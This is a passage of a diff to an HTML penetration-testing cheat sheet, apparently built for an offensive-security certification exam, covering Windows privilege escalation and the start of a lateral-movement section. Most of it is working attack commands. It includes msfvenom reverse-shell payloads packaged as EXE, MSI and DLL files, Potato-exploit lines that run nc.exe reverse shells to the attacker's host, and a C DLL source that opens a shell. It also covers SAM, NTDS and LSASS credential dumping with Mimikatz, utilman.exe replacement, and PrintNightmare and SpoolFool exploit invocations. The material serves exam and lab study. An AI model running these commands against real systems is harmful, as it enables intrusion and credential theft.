-REM copy /y "&lt;PathName-from-sc-qc&gt;" C:\Windows\Temp\svc-orig.exe
-REM Create shell.exe first — it does not exist yet in this block (the msfvenom
-REM line lives in the unquoted-path block above; repeat it here on Kali):
-REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/shell.exe
-REM   (target, after transfer) copy /y C:\Users\Public\shell.exe "&lt;PathName-from-sc-qc&gt;"
-sc stop VulnService &amp;&amp; sc start VulnService
-REM RESTORE: copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%" (parsed from svc-backup.txt above) then restart.
-</code></pre></details><details id="ref-13-18-registry-alwaysinstallelevated"><summary>📋 13.18 Registry &amp; AlwaysInstallElevated</summary><pre class="ref-code"><code class="language-cmd">REM ── ALWAYSINSTALLELEVATED ──────────────────────────────────────
-reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-REM PRE-CHECK: BOTH hives must be 0x1 before an MSI will elevate.
-REM Abort if either value is not 0x1 — the exploit will not work.
-REM Both = 0x1 → create malicious MSI (on Kali), TRANSFER it, then install:
-REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f msi -o /tmp/evil.msi
-REM   Transfer /tmp/evil.msi to the target (§15.2) — e.g. to C:\Users\Public\evil.msi —
-REM   and run msiexec from THAT directory. msiexec runs on the target, so the
-REM   file must be on the target first; msfvenom alone never puts it there.
-msiexec /qn /i C:\Users\Public\evil.msi /l*v C:\Users\Public\evil-install.log  # /qn shows nothing on failure — read the log: type C:\Users\Public\evil-install.log
-
-REM ── AUTORUNS WITH WEAK PERMS ───────────────────────────────────
-reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
-reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
-REM Check if any listed binary is writable:
-icacls "C:\path\to\autorun.exe"
-REM If writable → replace with shell
-
-REM ── AUTOLOGON CREDENTIALS ──────────────────────────────────────
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultDomainName  # the password is useless without its domain/user pairing
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
-REM DefaultPassword outcomes — read them correctly:
-REM   ERROR "The system was unable to find the specified registry key or value"
-REM     = the value is ABSENT (negative result, not a failed check)
-REM   DefaultPassword    REG_SZ    (empty) = the value exists but is empty
-REM   DefaultPassword    REG_SZ    &lt;value&gt; = a stored autologon password (record it, do not reuse blindly)
-</code></pre></details><details id="ref-13-19-token-impersonation-potato-attacks"><summary>POTATO 13.19 Token Impersonation --- Potato Attacks</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ when prerequisites match · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><table><thead><tr><th>Tool</th><th>Windows build</th><th>Prerequisite</th></tr></thead><tbody><tr><td>GodPotato</td><td>Windows 2012+</td><td>SeImpersonate / SeAssignPrimaryToken</td></tr><tr><td>PrintSpoofer</td><td>Windows 10 / Server 2016, 2019</td><td>Spooler running; SeImpersonate</td></tr><tr><td>JuicyPotato</td><td>Windows &lt; 10 1809 / Server 2016 and older</td><td>Correct CLSID for the exact OS; SeImpersonate</td></tr><tr><td>RoguePotato</td><td>Windows 10 1809+ / Server 2019</td><td>SeImpersonate; remote OXID resolver reachable</td></tr><tr><td>SweetPotato</td><td>Combined (EfsRpc and others)</td><td>SeImpersonate; matching technique for the build</td></tr></tbody></table><p><b>Validation first:</b> run every Potato with <code>whoami</code> before any reverse shell — a reverse shell only after SYSTEM is proven. Pre-flight on Kali (real values — $LPORT is never exported as a runnable command in the Windows sections otherwise): <code>export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT</code>. Every <code>$LHOST/$LPORT</code> below uses those values.</p><pre class="ref-code"><code class="language-powershell"># ── CHECK PRIVILEGES ──
-whoami /priv | findstr "SeImpersonatePrivilege\|SeAssignPrimaryTokenPrivilege"
-# These are held by: IIS AppPool, MSSQL Service, Network Service accounts
-
-# ── GODPOTATO (most universal — Windows 2012+) ──
-.\GodPotato.exe -cmd "cmd /c whoami"
-# Only after whoami proves SYSTEM:
-.\GodPotato.exe -cmd "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
-
-# ── PRINTSPOOFER (Windows 10 / Server 2016, 2019) ──
-sc query Spooler    # Must be running
-.\PrintSpoofer.exe -i -c "cmd /c whoami"
-# Only after whoami proves SYSTEM — shell line is IDENTICAL except the command
-# (the old line dropped -i with no explanation; keep the validated form):
-.\PrintSpoofer.exe -i -c "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
-
-# ── JUICYPOTATO (Windows &lt; 10 1809 / Server 2016 and older) ──
-# Need the CLSID for THIS exact OS build — {CLSID} is a placeholder, not a value.
-# Look it up in the JuicyPotato CLSID list (ohpe/juicy-potato repo, CLSID folder):
-# pick the CLSID row matching your systeminfo build, then substitute it below.
-# No CLSID table is recorded in this file — do not guess one.
-# Validate with whoami only — do NOT create a persistent admin account:
-.\JuicyPotato.exe -l 1337 -p "cmd.exe" -a "/c whoami" -t * -c {CLSID-FOR-THIS-BUILD}
-
-# ── ROGUEPOTATO (Windows 10 1809+ / Server 2019) ──
-# Kali listener on 9999 FIRST — RoguePotato connects back to it:
-nc -lvnp 9999
-.\RoguePotato.exe -r $LHOST -e "cmd.exe /c whoami" -l 9999  # validate with whoami FIRST, before any reverse shell
-.\RoguePotato.exe -r $LHOST -e "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd" -l 9999
-
-# ── SWEETPOTATO (combined) ──
-.\SweetPotato.exe -e EfsRpc -p C:\Windows\System32\cmd.exe -a "/c whoami"  # validate with the SAME -e form as the execution line
-dir C:\Users\Public\nc.exe  # must exist — transfer it first (§15.2), or the line below fails
-.\SweetPotato.exe -e EfsRpc -p C:\Users\Public\nc.exe -a "$LHOST $LPORT -e cmd"
-</code></pre><p><strong>Reference:</strong> <a data-pre-exam-only href="https://hacktricks.wiki/windows-hardening/windows-local-privilege-escalation/juicypotato.html" target="_blank" rel="noopener noreferrer">HackTricks — JuicyPotato (Windows local privilege escalation) ↗</a></p></details><details id="ref-13-20-sensitive-privilege-abuse"><summary>💾 13.20 Sensitive Privilege Abuse</summary><pre class="ref-code"><code class="language-powershell"># ── SeBackupPrivilege → SAM/NTDS dump ──
-# GATE: NTDS.dit exists ONLY on a domain controller. If this host is
-# NOT a DC, skip the diskshadow/NTDS block and use the SAM/SYSTEM/
-# SECURITY saves below instead.
-# DC ONLY — dump with diskshadow:
-Set-Content -Path C:\Windows\Temp\s.dsh -Value "set context persistent nowriters`nadd volume c: alias tmp`ncreate`nexpose %tmp% z:"
-diskshadow.exe /s C:\Windows\Temp\s.dsh
-robocopy /b z:\Windows\NTDS\ C:\Windows\Temp\ ntds.dit
-# CLEANUP — delete the shadow copy you created, or it persists on the target:
-vssadmin delete shadows /for=C: /quiet
-Set-Content -Path C:\Windows\Temp\delete-shadows.dsh -Value "delete shadows all"  # create the cleanup file FIRST — the line below fails without it
-# diskshadow equivalent if you used diskshadow: diskshadow.exe /s delete-shadows.dsh
-#   (file contains: delete shadows all)
-# Transfer ntds.dit + SYSTEM to Kali (§15.4) → impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
-# Any host with SeBackup — save all three local hives (not SYSTEM alone):
-reg save HKLM\SAM C:\Windows\Temp\SAM
-reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM
-reg save HKLM\SECURITY C:\Windows\Temp\SECURITY
-# Transfer ALL THREE files to Kali (§15.4 — download them, e.g. via Evil-WinRM
-# `download C:\Windows\Temp\SAM SAM` or the §15.2 methods) — the dumped
-# material never reaches Kali on its own — then:
-#   impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
-
-# ── SeRestorePrivilege → write any file ──
-# Validate NON-destructively first: write a test file to a protected
-# path (e.g. C:\Windows\System32\test-seRestore.txt) and confirm it
-# lands — that proves the privilege without touching a system binary.
-# Only then consider utilman, and BACK UP the original first:
-# GATE: icacls must show write access (TrustedInstaller owns it) AND you need
-# RDP/GUI login-screen access (Win+U) — without both, park this path:
-icacls C:\Windows\System32\utilman.exe
-copy C:\Windows\System32\utilman.exe C:\Windows\System32\utilman.exe.bak
-copy C:\Windows\System32\cmd.exe C:\Windows\System32\utilman.exe
-# At Windows login screen → Win+U → cmd as SYSTEM
-# NOTE: Win+U may not be reachable in the exam (no GUI/RDP) — if there
-# is no login-screen access, this path is unusable; restore the backup:
-# copy /y C:\Windows\System32\utilman.exe.bak C:\Windows\System32\utilman.exe
-
-# ── SeDebugPrivilege → dump LSASS ──
-# These lines run INSIDE Mimikatz — invoke it first (transfer mimikatz.exe
-# to the target first, §15.2, and verify its hash):
-.\mimikatz.exe
-privilege::debug
-sekurlsa::logonpasswords
-
-# ── SeLoadDriverPrivilege → kernel driver ──
-# Requires a vulnerable SIGNED driver file actually present (see 13.7 — check
-# the file + signature first; no signed driver = no path). If one is available:
-#   1. Transfer the driver (e.g. Capcom.sys) to the target (§15.2).
-#   2. Do NOT validate with sc create/start — it needs admin, which a low-priv
-#      user does not have. The low-priv check is driver presence/signature only (above).
-#   3. Trigger the driver's vulnerable IOCTL with the matching exploit for
-#      THIS driver version — no generic trigger is recorded in this file.
-#   4. Cleanup: sc stop Capcom; sc delete Capcom; remove the driver file.
-</code></pre></details><details id="ref-13-21-dll-hijacking"><summary>📂 13.21 DLL Hijacking</summary><pre class="ref-code"><code class="language-bash"># ── FIND MISSING DLL OPPORTUNITIES ──
-# Use Procmon on Windows: filter Result=NAME NOT FOUND + .dll in path
-# Or use winpeas output which lists writable directories in PATH
-
-# ── CREATE MALICIOUS DLL ──
-# Pre-flight on Kali (real values):
-#   export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT
-# The output DLL MUST be named exactly after the missing DLL Procmon found —
-# `missing.dll` is not a real DLL name and will never be loaded. Replace
-# <MISSING_DLL_NAME> with the exact NAME NOT FOUND filename from Procmon, then
-# place the DLL in the writable searched directory Procmon showed (usually the
-# application directory — see the search-order note below):
-msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o <MISSING_DLL_NAME>.dll
-
-# C template (more reliable):
-# The old heredoc was QUOTED (<< 'EOF'), so the shell did NOT expand $LHOST /
-# $LPORT at generation time — and the DLL runs on Windows, where $LHOST is not
-# a variable at all. The compiled DLL literally tried `nc.exe $LHOST $LPORT`.
-# Use an UNQUOTED heredoc so $LHOST/$LPORT expand on KALI at generation time,
-# and verify the baked-in values in the generated file before compiling:
-cat &gt; evil.c &lt;&lt; EOF
-#include &lt;windows.h&gt;
-BOOL APIENTRY DllMain(HMODULE h, DWORD reason, LPVOID reserved) {
-    if (reason == DLL_PROCESS_ATTACH)
-        system("cmd /c \"C:\\Users\\Public\\nc.exe $LHOST $LPORT -e cmd\"");
-    return TRUE;
-}
-EOF
-grep -F 'nc.exe' evil.c   # must show the LITERAL Kali IP and port, e.g. nc.exe 10.10.14.5 4444 — if it still shows $LHOST, stop and fix the expansion
-x86_64-w64-mingw32-gcc -shared -o &lt;MISSING_DLL_NAME&gt;.dll evil.c -lws2_32
-# (Alternative: keep the heredoc quoted and replace a #define/placeholder with
-# the literal IP:port by hand before compiling — same rule: the DLL must contain
-# literal values, never $LHOST.)
-
-# DLL SEARCH ORDER (Windows) — depends on SafeDllSearchMode:
-# SafeDllSearchMode ON (default on modern Windows):
-# 1. Application directory  ← most common hijack location
-# 2. System32 (C:\Windows\System32)
-# 3. System directory (C:\Windows\System, 16-bit)
-# 4. Windows directory (C:\Windows)
-# 5. Current directory
-# 6. PATH directories
-# SafeDllSearchMode OFF: current directory moves to #2, right after the
-# application directory. Check it:
-#   reg query "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager" /v SafeDllSearchMode
-#   (1 = on, 0 = off)
-# KnownDLLs are always loaded from System32 regardless of the order —
-# a DLL listed under HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\
-# KnownDLLs cannot be hijacked this way; check before assuming a load.
-# Primary check is Procmon, not this list — filter:
-#   Result is NAME NOT FOUND AND Path ends with .dll
-# (plus Process Name = target process). Only a missing DLL in a
-# writable searched location is a real candidate.
-</code></pre></details><details id="ref-13-22-windows-kernel-cves"><summary>📋 13.22 Windows Kernel CVEs</summary><pre class="ref-code"><code class="language-powershell"># ── CHECK PATCH LEVEL FIRST — KERNEL/CVE IS LAST RESORT ──
-# Confirm exact build + installed hotfixes (Get-HotFix above) BEFORE any
-# PoC. A version match alone does not prove exploitability, and a
-# kernel/driver PoC can crash the host — open a second shell and save
-# proof first. Get-HotFix only: WMIC is deprecated/absent on newer Windows.
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
-powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn"
-
-# ── WATSON / SHERLOCK ──
-# See 13.1 for the automated pass (Watson) and 13.16 for the manual checks —
-# not re-listed here. Sherlock is DEPRECATED and unmaintained — use Watson /
-# PrivescCheck instead. If you must run it, dot-source a local copy only
-# (never IEX over plain HTTP) and check its hash first:
-#   &amp; { . .\Sherlock.ps1; Find-AllVulns }
-
-# ── KEY EXPLOITS ──
-# $TARGET = the host under test (target IP from the enumeration notes):
-#   export TARGET='<target-ip>'   (Kali) — $TARGET is used below and in the AD chain.
-# MS16-032 — Win7-10 / 2008-2012R2:
-# Download/dot-source the script FIRST — Invoke-MS16032 does not exist until
-# the MS16-032 script is on the target and dot-sourced (transfer it, §15.2):
-#   &amp; { . .\Invoke-MS16032.ps1 }
-Invoke-MS16032 -Application cmd.exe -commandline "/c whoami"  # validate primitive first; avoid persistent account creation
-
-# CVE-2021-1675 / CVE-2021-34527 — PrintNightmare: REMOTE / AD path, NOT
-# local privesc. It attacks the Print Spooler on a remote host/DC — run it
-# from the AD chain, not as a local kernel exploit. Verify exact affected
-# build, patches, and Spooler state first:
-# PrintNightmare needs the PoC script AND an SMB share serving evil.dll — neither
-# exists yet in this section. Download CVE-2021-1675.py first, then set up the
-# share (§15.1: impacket-smbserver share /tmp/share) and create evil.dll:
-#   msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o /tmp/share/evil.dll
-python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET" -dc-ip "$DC_IP" "\\$LHOST\share\evil.dll"  # omit :password; prefer the PoC's interactive prompt
-
-# CVE-2020-0796 — SMBGhost (Win10 1903/1909 — not 2004+):
-# Local LPE only (not remote — don't confuse versions)
-
-# CVE-2022-21999 — SpoolFool (Win10/Server with Print Spooler):
-# Create evil.dll first (it was never created in this section):
-#   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o /tmp/evil.dll
-#   Transfer it to the target (§15.2) next to SpoolFool.exe, then:
-.\SpoolFool.exe -dll evil.dll
-</code></pre></details><hr/><blockquote><p><strong>Phase 5 — Move</strong> (pivot, transfer, execution). One canonical phase name is used everywhere in this app: <strong>Move</strong>. “Pivot, transfer, execute” is the description of what this phase covers, not a second phase name. Pre-exam only for external links; everything exam-day is offline in this app.</p></blockquote><h2 id="ref-14-lateral-movement-pivoting">14. LATERAL MOVEMENT &amp; PIVOTING</h2><blockquote><p><strong>2026 rule:</strong> every pivot changes your attack surface. Re-enumerate instead of assuming the old network view still applies.</p><p><strong>Metasploit must NOT be used for pivoting</strong> — use Ligolo/Chisel/SSH/socat only (see exam rules).</p></blockquote><details id="ref-14-0-setup-once-before-any-pivot" open><summary>🧰 14.0 Setup Once — Before Any Pivot, Transfer, or Callback</summary><p><strong>Run this block first.</strong> Every <code>$VARIABLE</code> below is used verbatim in §14–§16; nothing in this file works pasted without it.</p><pre class="ref-code"><code class="language-bash"># Attack interface: tun0 is usual; if yours differs, set LHOST manually.
+</code></pre><p>If <strong>privileged context + control + trigger</strong> are not all present, keep enumerating.</p></details><blockquote><p><strong>Phase 5 — Move</strong> (pivot, transfer, execution). One canonical phase name is used everywhere in this app: <strong>Move</strong>. “Pivot, transfer, execute” is the description of what this phase covers, not a second phase name. Pre-exam only for external links; everything exam-day is offline in this app.</p></blockquote><h2 id="ref-14-lateral-movement-pivoting">14. LATERAL MOVEMENT &amp; PIVOTING</h2><blockquote><p><strong>2026 rule:</strong> every pivot changes your attack surface. Re-enumerate instead of assuming the old network view still applies.</p><p><strong>Metasploit must NOT be used for pivoting</strong> — use Ligolo/Chisel/SSH/socat only (see exam rules).</p></blockquote><details id="ref-14-0-setup-once-before-any-pivot" open><summary>🧰 14.0 Setup Once — Before Any Pivot, Transfer, or Callback</summary><p><strong>Run this block first.</strong> Every <code>$VARIABLE</code> below is used verbatim in §14–§16; nothing in this file works pasted without it.</p><pre class="ref-code"><code class="language-bash"># Attack interface: tun0 is usual; if yours differs, set LHOST manually.
 export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
 echo "LHOST=$LHOST"
 export LPORT=4444
